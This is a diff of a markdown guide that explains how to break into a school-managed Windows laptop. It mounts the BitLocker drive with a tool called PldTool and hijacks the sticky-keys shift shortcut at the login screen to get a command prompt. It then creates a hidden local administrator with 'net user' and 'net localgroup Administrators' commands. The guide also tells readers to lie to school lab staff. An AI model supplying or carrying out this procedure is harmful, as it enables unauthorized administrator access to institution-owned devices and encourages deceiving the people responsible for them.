@@ -46,7 +46,7 @@ Be prepared to go to your school's computer lab and lie through your teeth about
    sudo apt install git dislocker
    git clone https://github.com/pldhacks/PldTool 
    cd PldTool
-   sudo ./pld.py --nosleep --sticky-keys --leave-mount --bitlocker <INSERT BITLOCKER KEY HERE>
+   sudo ./pld.py --nosleep --sticky-actions --leave-mount --bitlocker <INSERT BITLOCKER KEY HERE>
    cd windows-mnt/Windows/System32
    wget "https://download.mozilla.org/?product=firefox-latest-ssl&os=win64&lang=en-US" -O "ffoxinstall.exe"
    cd ../../../
@@ -63,13 +63,14 @@ Be prepared to go to your school's computer lab and lie through your teeth about
 
 ### Create new user in windows
 1. Go to the login screen in windows
-2. Spam the shift key
+2. Spam the shift key and select command prompt from the spawned TUI menu
 3. Type the following in the command prompt that pops up in order to create a new user:
    ```sh
    net user /add <USER> <PASSWORD>
    net localgroup Administrators /add <USER>
    shutdown /l
    ```
+   **Before every login, you have to spam the shift key and readmin the created user!**
 4. Log into your new account!
 5. Use file explorer to copy \Windows\System32\ffoxinstall.exe to your downloads folder
 6. Run ffoxinstall.exe to install firefox
